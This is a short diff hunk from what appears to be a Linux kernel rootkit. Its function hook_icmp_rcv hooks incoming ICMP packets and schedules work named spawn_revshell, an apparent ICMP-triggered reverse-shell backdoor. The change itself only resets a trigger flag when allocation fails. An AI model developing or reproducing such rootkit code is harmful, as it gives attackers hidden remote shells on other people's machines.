@@ -257,6 +257,8 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
                     if (rw) {
                         INIT_WORK(&rw->work, spawn_revshell);
                         schedule_work(&rw->work);
+                    } else {
+                        atomic_set(&trigger_inflight, 0);
                     }
                 }
             }
